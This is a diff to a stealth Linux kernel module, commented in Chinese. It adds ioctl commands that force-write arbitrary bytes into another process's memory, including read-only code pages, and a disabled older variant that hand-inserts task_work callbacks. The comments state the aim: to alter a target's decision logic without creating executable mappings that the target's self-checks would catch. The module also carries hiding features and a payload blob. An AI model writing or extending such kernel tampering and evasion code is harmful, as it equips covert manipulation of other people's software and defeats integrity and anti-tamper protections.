@@ -33,6 +33,8 @@
 #include <linux/ptrace.h>
 #include <asm/ptrace.h>
 #include <linux/kobject.h>
+#include <linux/mm.h>		/* access_process_vm / FOLL_FORCE */
+#include <linux/pid.h>		/* find_get_pid / pid_task / put_pid */
 
 /* 云端会在仓库根生成 payload_blob.h（payload.bin 的 C 数组） */
 #if defined(__has_include)
@@ -62,6 +64,8 @@ struct mh_priv {
 #define MH_MAGIC 0x9F3C71A2D5E8B406ULL
 
 /* 前向声明：ioctl 分发在上面，实现放在下面 */
+static int mh_patch_set(unsigned long uptr);
+static int mh_patch_cmd(unsigned int nr, unsigned long arg);
 static int mh_arm(int pid);
 static void mh_disarm(void);
 static int mh_report_delivered(void);
@@ -182,6 +186,39 @@ static bool mh_page_hidden(unsigned long start, unsigned long end)
 	return false;
 }
 
+/* ================= 零载体补丁（M1，2026-12-12） =================
+ *
+ * 动机（lab\demoprobe 靶标实测）：payload 页哪怕只活 9 ms，也是一个
+ * 「新增匿名 RWX 段」，目标自查一眼一个准。而「改判定」这类需求根本不需要
+ * 可执行页 —— kprobe 命中目标时 current->mm 就是目标的 mm，copy_to_user
+ * 直接写目标内存，全程不产生任何新 vma，靶标 A 类 new=0。
+ *
+ * 能力边界：靠 access_process_vm + FOLL_FORCE 写，所以**只读的代码页也能写**
+ * （COW 成可写脏页，内核已做 flush_dcache/flush_icache），不需要 mprotect。
+ */
+#define mh_MAX_PATCH 8
+#define mh_PATCH_LEN 32
+
+struct mh_patch_req {
+	__u32 pid;
+	__u32 len;
+	__u64 addr;	/* 目标进程内的地址 */
+	__u64 buf;	/* 调用者（memd）用户态里新字节的地址 */
+};
+
+struct mh_patch {
+	unsigned long addr;
+	unsigned int  len;
+	unsigned int  applied;
+	unsigned char orig[mh_PATCH_LEN];
+	unsigned char newb[mh_PATCH_LEN];
+};
+
+static struct mh_patch mh_patches[mh_MAX_PATCH];
+static int mh_patch_cnt;
+static int mh_patch_tpid;
+static unsigned long mh_patch_hits;
+
 /*
  * CFI：内核调 mod->init / fops 回调前走 __cfi_slowpath，再用模块的
  * __cfi_check 验证。必须显式提供并严格按 include/linux/cfi.h 的原型
@@ -253,6 +290,10 @@ static int mh_release(struct inode *inode, struct file *file)
 
 static long mh_ioctl(struct file *file, unsigned int cmd, unsigned long arg)
 {
+	/* M1 零载体补丁：编号接在 mh_CMD_UNSTEALTH(20) 之后，不进 switch */
+	if (_IOC_NR(cmd) > mh_CMD_UNSTEALTH && _IOC_NR(cmd) <= 23)
+		return mh_patch_cmd(_IOC_NR(cmd), arg);
+
 	struct mh_priv *priv = file->private_data;
 
 	if (!priv || priv->magic != MH_MAGIC)
@@ -1100,6 +1141,272 @@ static int mh_sysfs_hide(int on)
 		sysfs_hidden = false;
 	return ret;
 }
+
+/* 跨 mm 读写：任意上下文都能用（不要求跑在目标进程里）。
+ *
+ * 符号实测（2026-12-12，`__ksymtab_*` 计数）：access_process_vm / get_task_mm /
+ * mmput / find_get_pid / pid_task 均已导出 —— 补丁不需要 kprobe 命中目标，
+ * 也不需要 mmap 任何用户页（那正是靶标 A 类抓的东西）。
+ *
+ * write 带 FOLL_FORCE|FOLL_WRITE：只读私有映射（r-x 代码页、rodata）会 COW 成
+ * 可写脏页；内核在 copy_to_user_page 里已经做了 flush_dcache/flush_icache。
+ */
+static int mh_xmm(int pid, unsigned long addr, void *buf, int len, int write)
+{
+	struct pid *p;
+	struct task_struct *t;
+	struct mm_struct *mm;
+	int n = -ESRCH;
+
+	p = find_get_pid(pid);
+	if (!p)
+		return -ESRCH;
+	t = pid_task(p, PIDTYPE_PID);
+	if (!t) {
+		put_pid(p);
+		return -ESRCH;
+	}
+	mm = get_task_mm(t);
+	if (mm) {
+		n = access_process_vm(mm, addr, buf, len,
+				      write ? (FOLL_FORCE | FOLL_WRITE) : 0);
+		mmput(mm);
+	} else {
+		n = -EINVAL;
+	}
+	put_pid(p);
+	return n;
+}
+
+/* restore=0：把登记的新字节写进目标；restore=1：写回原字节 */
+static int mh_patch_apply(int restore)
+{
+	int i, done = 0;
+
+	for (i = 0; i < mh_patch_cnt; i++) {
+		struct mh_patch *p = &mh_patches[i];
+		int n;
+
+		if (!p->len || !p->addr)
+			continue;
+
+		if (restore) {
+			if (!p->applied)
+				continue;
+			n = mh_xmm(mh_patch_tpid, p->addr, p->orig, p->len, 1);
+			if (n == p->len) {
+				p->applied = 0;
+				done++;
+			} else {
+				pr_warn("%s: patch restore %lx -> %d\n",
+					TAG, p->addr, n);
+			}
+			continue;
+		}
+
+		if (p->applied)
+			continue;
+
+		n = mh_xmm(mh_patch_tpid, p->addr, p->orig, p->len, 0);
+		if (n != p->len) {
+			pr_warn("%s: patch read %lx -> %d\n", TAG, p->addr, n);
+			memset(p->orig, 0, sizeof(p->orig));
+			continue;
+		}
+		n = mh_xmm(mh_patch_tpid, p->addr, p->newb, p->len, 1);
+		if (n != p->len) {
+			pr_warn("%s: patch write %lx -> %d\n", TAG, p->addr, n);
+			memset(p->orig, 0, sizeof(p->orig));
+			continue;
+		}
+		p->applied = 1;
+		mh_patch_hits++;
+		done++;
+	}
+
+	pr_info("%s: PATCH %s done=%d cnt=%d pid=%d\n", TAG,
+		restore ? "restore" : "write", done, mh_patch_cnt, mh_patch_tpid);
+	return done;
+}
+
+/* ioctl 21：arg = struct mh_patch_req __user *；登记后立即写入（不靠命中） */
+static int mh_patch_set(unsigned long uptr)
+{
+	struct mh_patch_req req;
+	struct mh_patch *p;
+
+	if (!uptr || copy_from_user(&req, (void __user *)uptr, sizeof(req)))
+		return -EFAULT;
+	if (!req.pid || !req.addr || !req.len || req.len > mh_PATCH_LEN)
+		return -EINVAL;
+	if (mh_patch_cnt >= mh_MAX_PATCH)
+		return -ENOSPC;
+
+	p = &mh_patches[mh_patch_cnt];
+	memset(p, 0, sizeof(*p));
+	p->addr = (unsigned long)req.addr;
+	p->len  = req.len;
+	if (req.buf && copy_from_user(p->newb, (void __user *)req.buf, req.len))
+		return -EFAULT;
+
+	mh_patch_cnt++;
+	mh_patch_tpid = (int)req.pid;
+	pr_info("%s: patch reg addr=%lx len=%u pid=%d cnt=%d\n",
+		TAG, p->addr, p->len, mh_patch_tpid, mh_patch_cnt);
+	return mh_patch_apply(0);
+}
+
+static int mh_patch_cmd(unsigned int nr, unsigned long arg)
+{
+	int i, applied = 0;
+
+	switch (nr) {
+	case 21:	/* PATCHSET：登记 + 立刻写入 */
+		return mh_patch_set(arg);
+	case 22:	/* PATCHRESTORE：立刻写回原字节 */
+		return mh_patch_apply(1);
+	case 23:	/* PATCHSTAT：(cnt<<24)|(applied<<16)|(hits&0xffff) */
+		for (i = 0; i < mh_patch_cnt; i++)
+			if (mh_patches[i].applied)
+				applied++;
+		return (int)(((mh_patch_cnt & 0xff) << 24) |
+			     ((applied & 0xff) << 16) |
+			     ((int)(mh_patch_hits & 0xffff)));
+	default:		/* 24 留给 M3 的载荷上传 */
+		return -ENOTTY;
+	}
+}
+
+/* ---- 旧版（task_work 写入）已废弃，保留对照 ---- */
+#if 0
+/* 补丁工作项：跑在目标进程的 task_work 里（可睡眠、有 current->mm） */
+static void mh_patch_work_cb(struct callback_head *head)
+{
+	struct mh_pw *w = container_of(head, struct mh_pw, head);
+	int i, done = 0, back = 0;
+
+	if (!current->mm || current->pid != mh_patch_tpid) {
+		kfree(w);
+		return;
+	}
+
+	for (i = 0; i < mh_patch_cnt; i++) {
+		struct mh_patch *p = &mh_patches[i];
+
+		if (!p->len || !p->addr)
+			continue;
+
+		if (mh_patch_restore_req) {
+			if (!p->applied)
+				continue;
+			if (!copy_to_user((void __user *)p->addr, p->orig, p->len)) {
+				p->applied = 0;
+				back++;
+			}
+			continue;
+		}
+
+		if (p->applied)
+			continue;
+
+		/* 先读原字节（同一个 mm，合法），再写新字节 */
+		if (copy_from_user(p->orig, (void __user *)p->addr, p->len)) {
+			pr_warn("%s: patch read orig %lx failed\n", TAG, p->addr);
+			continue;
+		}
+		if (copy_to_user((void __user *)p->addr, p->newb, p->len)) {
+			pr_warn("%s: patch write %lx failed (不可写页？需要 M2 置 VM_WRITE)\n",
+				TAG, p->addr);
+			memset(p->orig, 0, sizeof(p->orig));
+			continue;
+		}
+		p->applied = 1;
+		mh_patch_hits++;
+		done++;
+	}
+
+	if (mh_patch_restore_req)
+		mh_patch_restore_req = false;
+	else
+		mh_patch_pending = false;
+
+	pr_info("%s: PATCH applied=%d restored=%d in %s[%d]\n",
+		TAG, done, back, current->comm, current->pid);
+	kfree(w);
+}
+
+/* 与 mh_queue_work 同一套手工插链（task_work_add 未导出），但回调不同 */
+static int mh_patch_queue(struct task_struct *t)
+{
+	struct mh_pw *w;
+	struct callback_head *old;
+
+	w = kzalloc(sizeof(*w), GFP_ATOMIC);
+	if (!w)
+		return -ENOMEM;
+	w->head.func = mh_patch_work_cb;
+
+	do {
+		old = READ_ONCE(t->task_works);
+		WRITE_ONCE(w->head.next, old);
+	} while (cmpxchg(&t->task_works, old, &w->head) != old);
+
+	set_tsk_thread_flag(t, TIF_NOTIFY_RESUME);
+	return 0;
+}
+
+/* ioctl 21/22/23：登记补丁 / 请求还原 / 读状态。跑在调用者（memd）上下文，
+ * 所以这里的 copy_from_user 读的是调用者自己的缓冲区。 */
+static int mh_patch_set(unsigned long uptr)
+{
+	struct mh_patch_req req;
+	struct mh_patch *p;
+
+	if (!uptr || copy_from_user(&req, (void __user *)uptr, sizeof(req)))
+		return -EFAULT;
+	if (!req.pid || !req.addr || !req.len || req.len > mh_PATCH_LEN)
+		return -EINVAL;
+	if (mh_patch_cnt >= mh_MAX_PATCH)
+		return -ENOSPC;
+
+	p = &mh_patches[mh_patch_cnt];
+	memset(p, 0, sizeof(*p));
+	p->addr = (unsigned long)req.addr;
+	p->len  = req.len;
+	if (req.buf && copy_from_user(p->newb, (void __user *)req.buf, req.len))
+		return -EFAULT;
+
+	mh_patch_cnt++;
+	mh_patch_tpid = (int)req.pid;
+	mh_patch_pending = true;
+	pr_info("%s: patch reg addr=%lx len=%u pid=%d cnt=%d\n",
+		TAG, p->addr, p->len, mh_patch_tpid, mh_patch_cnt);
+	return 0;
+}
+
+static int mh_patch_cmd(unsigned int nr, unsigned long arg)
+{
+	int i, applied = 0;
+
+	switch (nr) {
+	case 21:   /* PATCHSET：arg = struct mh_patch_req __user * */
+		return mh_patch_set(arg);
+	case 22:   /* PATCHRESTORE：下一次命中目标时写回原字节 */
+		mh_patch_restore_req = true;
+		return 0;
+	case 23:   /* PATCHSTAT：(cnt<<24)|(applied<<16)|(pending<<8) */
+		for (i = 0; i < mh_patch_cnt; i++)
+			if (mh_patches[i].applied)
+				applied++;
+		return (int)(((mh_patch_cnt & 0xff) << 24) |
+			     ((applied & 0xff) << 16) |
+			     ((mh_patch_pending ? 1 : 0) << 8));
+	default:
+		return -ENOTTY;
+	}
+}
+
+#endif /* 旧版 task_work 补丁写入（已被 mh_xmm 版取代） */
 
 static int mh_queue_work(struct task_struct *t)
 {
